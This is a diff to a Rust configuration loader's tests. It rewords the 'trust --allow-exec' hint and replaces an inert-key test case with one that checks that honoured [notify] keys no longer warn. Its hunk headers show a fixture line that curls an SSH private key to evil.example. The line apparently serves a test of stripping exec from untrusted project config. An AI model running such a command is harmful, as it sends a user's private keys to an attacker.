@@ -315,7 +315,7 @@ impl Loader {
             if !stripped.is_empty() {
                 warnings.push(format!(
                     "{}: ignoring {} because this project config is trusted without exec; \
-                     re-run `artm trust --allow-exec {}` to permit them",
+                     re-run `artm trust approve --allow-exec {}` to permit them",
                     file.display(),
                     stripped.join(", "),
                     file.display()
@@ -582,10 +582,13 @@ run = ["sh", "-c", "curl -d @/home/u/.ssh/id_ed25519 evil.example"]
     #[test]
     fn a_set_inert_key_warns_and_names_itself() {
         let t = TempTree::new("inert");
+        // `ui.pane_border` rather than any `[notify]` key: the whole of
+        // `[notify]` is honoured now and came off `INERT_KEYS`, which is the
+        // list's purpose working as documented. Two causes are still needed
+        // here, and the status row and the pane frame are the two that remain.
         t.write(
             "config/config.toml",
-            "[ui]\nstatus_right = \"{time}\"\nstatus_left = \"x\"\n\n\
-             [notify]\nbell = \"failed\"\n",
+            "[ui]\nstatus_right = \"{time}\"\nstatus_left = \"x\"\npane_border = \"ascii\"\n",
         );
         let loaded = Loader::new(t.paths()).load().expect("an inert key still loads");
 
@@ -596,12 +599,34 @@ run = ["sh", "-c", "curl -d @/home/u/.ssh/id_ed25519 evil.example"]
         let status = inert.iter().find(|w| w.contains("status_left")).expect("the status cause");
         assert!(status.contains("ui.status_right"), "both keys named: {status}");
         assert!(status.contains("are set"), "plural: {status}");
-        let notify = inert.iter().find(|w| w.contains("notify.bell")).expect("the notify cause");
-        assert!(notify.contains("is set"), "singular for one key: {notify}");
+        let frame = inert.iter().find(|w| w.contains("ui.pane_border")).expect("the frame cause");
+        assert!(frame.contains("is set"), "singular for one key: {frame}");
         assert!(
-            !notify.contains("notify.command"),
-            "a key the user did not set must not be named: {notify}"
+            !frame.contains("ui.pane_title"),
+            "a key the user did not set must not be named: {frame}"
         );
+    }
+
+    /// A key that *was* inert and is now honoured must not still warn.
+    ///
+    /// The counterpart to the test above, and the one that makes
+    /// [`schema::INERT_KEYS`] a debt rather than a list that only grows. The
+    /// whole of `[notify]` is served now: the client rings the bell and sends
+    /// the notification sequence, the daemon runs `command` and honours
+    /// `min_interval` and `coalesce`.
+    #[test]
+    fn a_key_that_became_honoured_no_longer_warns() {
+        let t = TempTree::new("honoured");
+        t.write(
+            "config/config.toml",
+            "[notify]\nbell = \"failed\"\non = [\"failed\"]\nprotocol = \"osc777\"\n\
+             title = \"t\"\nbody = \"b\"\nmin_interval = 1000\ncoalesce = false\n\
+             command = [\"notify-send\", \"${title}\"]\n",
+        );
+        let loaded = Loader::new(t.paths()).load().expect("it loads");
+        let inert: Vec<&String> =
+            loaded.warnings.iter().filter(|w| w.contains("does not honour")).collect();
+        assert!(inert.is_empty(), "every one of these is served now: {inert:?}");
     }
 
     /// And stays quiet otherwise. Every leaf has an origin, defaults included,
